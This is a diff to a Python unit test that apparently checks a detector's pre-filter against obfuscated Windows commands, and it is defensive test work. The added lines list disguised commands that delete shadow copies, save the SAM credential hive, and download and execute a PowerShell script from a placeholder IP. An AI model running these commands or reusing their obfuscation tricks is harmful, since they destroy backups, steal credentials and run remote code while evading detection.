@@ -343,6 +343,15 @@ class CheapLookCoversEveryCase(unittest.TestCase):
                 + list(MR3_EVASION.values()) + list(MR3_LOWERING.values())]
         cmds += list(MR2_EVASION.values()) + list(MR2_LOWERING.values())
         cmds += [DownloadExecuteUndecidable.BXOR, DownloadExecuteUndecidable.REVERSE]
+        # round 9: shapes _deobf resolved that the look turned away
+        cmds += [r'cmd.exe /v:on /c "!os:Windows_NT=vss!!os:Windows_NT=admin! delete shadows /all /quiet"',
+                 r'cmd.exe /v:on /c "!programdata:~4,1!!comspec:~-1!!programdata:~6,1! save HKLM\SAM C:\t\s.hiv"',
+                 "& (('iw')+('r')) http://198.51.100.7/a.ps1 | & (('ie')+('x'))",
+                 "& ('{0,1}{1,1}' -f 'iw','r') http://198.51.100.7/a.ps1",
+                 "& ('{1:}{0:}' -f 'admin','vss') delete shadows /all /quiet",
+                 "& ([string]::Join('',('i','e','x'))) (iwr http://198.51.100.7/a.ps1)",
+                 r"& (('re')+('g')) save HKLM\SAM C:\t\s.hiv",
+                 "& ('xi'[1]+'ex') (iwr http://198.51.100.7/a.ps1)"]
         self.assertEqual([c for c in cmds if not R._hint(c.lower())], [])
 
 
